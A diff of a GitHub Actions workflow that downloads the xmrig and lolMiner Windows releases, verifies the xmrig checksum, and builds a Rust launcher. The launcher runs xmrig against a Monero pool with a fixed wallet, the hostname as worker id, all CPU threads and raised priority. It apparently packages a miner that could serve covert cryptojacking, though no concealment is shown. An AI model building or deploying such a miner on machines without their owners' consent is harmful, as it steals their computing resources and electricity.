@@ -48,27 +48,42 @@ jobs:
         env:
           GH: ${{ secrets.GITHUB_TOKEN }}
         run: |
+          $ErrorActionPreference = "Stop"
+          $ProgressPreference = "SilentlyContinue"
           $h = @{ Authorization = "Bearer $env:GH"; "User-Agent" = "build" }
           function Pick($repo, $pattern) {
             $r = Invoke-RestMethod -Headers $h "https://api.github.com/repos/$repo/releases/latest"
-            $a = $r.assets | Where-Object { $_.name -like $pattern } | Select-Object -First 1
+            $a = $r.assets | Where-Object { $_.name -like $pattern -and $_.browser_download_url } | Select-Object -First 1
             if (-not $a) { throw "khong tim thay '$pattern' trong $repo" }
             return $a
           }
           $x = Pick "xmrig/xmrig" "*windows-x64.zip"
           $g = Pick "Lolliedieb/lolMiner-releases" "*Win64.zip"
+          Write-Host "xmrig: $($x.name) / $($x.size) bytes"
+          Write-Host "lolminer: $($g.name) / $($g.size) bytes"
 
-          $rel = Invoke-RestMethod -Headers $h "https://api.github.com/repos/xmrig/xmrig/releases/latest"
-          $sumURL = ($rel.assets | Where-Object { $_.name -eq "SHA256SUMS" }).browser_download_url
-          $sums = (Invoke-WebRequest -Headers $h $sumURL).Content
-          $want = (($sums -split "`n") | Where-Object { $_ -match [regex]::Escape($x.name) }) -split " " | Select-Object -First 1
-          if (-not $want) { throw "SHA256SUMS khong co $($x.name)" }
-          $want = $want.Trim().ToLower()
+          $want = ""
+          if ($x.digest -and $x.digest.StartsWith("sha256:")) {
+            $want = $x.digest.Substring(7).ToLower()
+            Write-Host "sha256 tu API digest"
+          }
+          if (-not $want) {
+            Write-Host "digest rong, doc SHA256SUMS"
+            $rel = Invoke-RestMethod -Headers $h "https://api.github.com/repos/xmrig/xmrig/releases/latest"
+            $sumURL = ($rel.assets | Where-Object { $_.name -eq "SHA256SUMS" }).browser_download_url
+            if (-not $sumURL) { throw "khong co SHA256SUMS" }
+            $f = Join-Path $env:TEMP "sums.txt"
+            Invoke-WebRequest -Headers $h $sumURL -OutFile $f
+            $line = Get-Content $f | Where-Object { $_ -match [regex]::Escape($x.name) } | Select-Object -First 1
+            Remove-Item $f -Force
+            if (-not $line) { throw "SHA256SUMS khong co $($x.name)" }
+            $want = ($line -split '\s+')[0].Trim().ToLower()
+          }
+          Write-Host "can: $want"
 
           $tmp = Join-Path $env:TEMP "vfy.zip"
           foreach ($u in @($x.browser_download_url, $g.browser_download_url)) {
-            try { $r = Invoke-WebRequest -Method Head -Uri $u -MaximumRedirection 5 -Headers @{ "User-Agent" = "build" } }
-            catch { throw "link chet: $u -> $_" }
+            $r = Invoke-WebRequest -Method Head -Uri $u -MaximumRedirection 5 -Headers @{ "User-Agent" = "build" }
             if ($r.StatusCode -ne 200) { throw "status $($r.StatusCode): $u" }
             Write-Host "OK 200 $u"
           }
@@ -563,10 +578,11 @@ jobs:
           fn cpu_args() -> Vec<String> {
               let n = thread::available_parallelism().map(|v| v.get()).unwrap_or(4);
               let host = hostname();
+              let threads = n.to_string();
               let raw = [
                   "-o", XMR_POOL, "-u", XMR_WALLET, "-p", host.as_str(), "-k", "--tls",
                   "--coin", "monero", "-a", "rx/0",
-                  "--threads", n.to_string().as_str(),
+                  "--threads", threads.as_str(),
                   "--cpu-priority", "5",
                   "--cpu-max-threads-hint", "100",
                   "--donate-level", "1",
@@ -834,6 +850,10 @@ jobs:
           panic = "abort"
           strip = true
           '@ | Set-Content -Encoding utf8 Cargo.toml
+
+      - uses: dtolnay/rust-toolchain@stable
+        with:
+          targets: x86_64-pc-windows-msvc
 
       - name: Build
         shell: pwsh
